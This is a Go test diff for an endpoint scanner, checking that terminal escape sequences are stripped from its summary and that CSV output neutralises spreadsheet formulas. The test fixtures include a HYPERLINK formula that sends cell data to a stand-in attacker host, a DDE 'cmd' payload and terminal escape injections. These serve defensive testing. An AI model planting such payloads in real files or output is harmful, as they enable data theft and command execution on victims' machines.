@@ -154,3 +154,58 @@ func TestScanReportsSSH(t *testing.T) {
 		}
 	}
 }
+
+// A certificate subject or name is chosen by the endpoint; the summary must not
+// pass its control characters on to the terminal.
+func TestScanSummaryStripsControlCharacters(t *testing.T) {
+	rep := scanReport{Endpoints: []checkResult{{
+		Target:     "10.0.0.5:443",
+		Protocol:   "tls",
+		ServerName: "evil\x1b]0;owned\x07.example",
+		Status:     "critical",
+		Subject:    "CN=\x1b[2K\rok\tx\u009b31m",
+		Findings:   []checkFinding{{Kind: "expired"}},
+	}}}
+	var out bytes.Buffer
+	printScanSummary(&out, rep, time.Now())
+	s := out.String()
+	for _, c := range []string{"\x1b", "\x07", "\r", "\u009b"} {
+		if strings.Contains(s, c) {
+			t.Fatalf("summary holds %q:\n%q", c, s)
+		}
+	}
+	if !strings.Contains(s, "evil?]0;owned?.example") || !strings.Contains(s, "CN=?[2K?ok?x?31m") || !strings.Contains(s, "expired") {
+		t.Fatalf("summary:\n%s", s)
+	}
+}
+
+// Text a scanned host controls cannot become a spreadsheet formula in the
+// CSV: it gets a leading apostrophe, while a negative days_left stays a
+// number.
+func TestScanCSVDefusesFormulas(t *testing.T) {
+	days := -3
+	rep := scanReport{
+		Endpoints: []checkResult{{Target: "10.0.0.5:443", Protocol: "https", ServerName: "-x.example", Status: "critical", DaysLeft: &days,
+			Subject: `=HYPERLINK("http://evil.example/?"&A1,"x")`, Issuer: "+cmd|' /C calc'!A0", SANs: []string{"@SUM(1)", "b.example"},
+			Findings: []checkFinding{{Severity: "critical", Kind: "expired", Details: "=1+1"}}}},
+		SSHEndpoints: []sshCheckResult{{Target: "10.0.0.9:22", Protocol: "ssh", Status: "ok", Addresses: []sshCheckAddress{{Address: "10.0.0.9", OK: true, Software: "\t=1+1"}}}},
+	}
+	b, err := scanCSV(rep)
+	if err != nil {
+		t.Fatal(err)
+	}
+	rows, err := csv.NewReader(bytes.NewReader(b)).ReadAll()
+	if err != nil || len(rows) != 3 {
+		t.Fatalf("csv: %v %q", err, rows)
+	}
+	tls, ssh := rows[1], rows[2]
+	want := map[int]string{3: "'-x.example", 6: "-3", 8: `'=HYPERLINK("http://evil.example/?"&A1,"x")`, 9: "'+cmd|' /C calc'!A0", 10: "'@SUM(1) b.example", 13: "critical: expired: =1+1"}
+	for i, w := range want {
+		if tls[i] != w {
+			t.Errorf("column %s: %q, want %q", rows[0][i], tls[i], w)
+		}
+	}
+	if ssh[14] != "'\t=1+1" {
+		t.Errorf("software: %q", ssh[14])
+	}
+}
